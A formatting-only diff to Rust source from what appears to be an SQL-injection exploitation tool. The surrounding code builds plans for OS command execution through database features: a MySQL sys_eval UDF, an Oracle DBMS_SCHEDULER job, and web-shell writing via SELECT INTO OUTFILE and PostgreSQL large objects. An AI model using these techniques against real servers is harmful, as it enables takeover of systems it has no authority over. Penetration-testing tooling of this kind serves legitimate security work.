@@ -125,9 +125,19 @@ impl OsPlan {
             return out;
         }
         for (i, s) in self.steps.iter().enumerate() {
-            out.push_str(&format!("-- {}. {}\n{}{}\n", i + 1, s.intent, s.sql, if s.sql.ends_with(';') { "" } else { ";" }));
+            out.push_str(&format!(
+                "-- {}. {}\n{}{}\n",
+                i + 1,
+                s.intent,
+                s.sql,
+                if s.sql.ends_with(';') { "" } else { ";" }
+            ));
             if let Some(u) = &s.undo {
-                out.push_str(&format!("-- undo: {}{}\n", u, if u.ends_with(';') { "" } else { ";" }));
+                out.push_str(&format!(
+                    "-- undo: {}{}\n",
+                    u,
+                    if u.ends_with(';') { "" } else { ";" }
+                ));
             }
         }
         if let Some(t) = &self.exec_template {
@@ -235,7 +245,8 @@ fn mysql_plan(p: &mut OsPlan) {
     p.caveats.push(
         "sys_eval truncates output at the UDF's fixed buffer (usually 4096 bytes)".to_string(),
     );
-    p.caveats.push("requires FILE privilege and a plugin_dir the DBMS can write".to_string());
+    p.caveats
+        .push("requires FILE privilege and a plugin_dir the DBMS can write".to_string());
 }
 
 // ---------------------------------------------------------------- PostgreSQL
@@ -315,9 +326,9 @@ fn oracle_plan(p: &mut OsPlan) {
          DBMS_SCHEDULER.RUN_JOB('XQLMAP_JOB'); END;"
             .to_string(),
     );
-    p.caveats
-        .push("output is not returned by the scheduler; use a file redirect and read it back"
-            .to_string());
+    p.caveats.push(
+        "output is not returned by the scheduler; use a file redirect and read it back".to_string(),
+    );
     p.caveats
         .push("CREATE JOB requires CREATE EXTERNAL JOB privilege".to_string());
 }
@@ -343,11 +354,7 @@ pub fn web_plan(dbms: &str, authorized: bool, path: &str) -> OsPlan {
         "mysql" | "mariadb" => {
             p.push_probeless(
                 "write the web shell",
-                format!(
-                    "SELECT {} INTO OUTFILE {}",
-                    lit_body(body),
-                    lit(path)
-                ),
+                format!("SELECT {} INTO OUTFILE {}", lit_body(body), lit(path)),
                 Some(format!("SELECT 1")),
             );
             p.push_probeless(
@@ -360,10 +367,7 @@ pub fn web_plan(dbms: &str, authorized: bool, path: &str) -> OsPlan {
             // lo_export writes arbitrary bytes from a large object to a path.
             p.push_probeless(
                 "stage the web shell as a large object",
-                format!(
-                    "SELECT lo_from_bytea(0, {}::bytea)",
-                    lit_body_pg(body)
-                ),
+                format!("SELECT lo_from_bytea(0, {}::bytea)", lit_body_pg(body)),
                 Some("SELECT lo_unlink(0)".to_string()),
             );
             p.push_probeless(
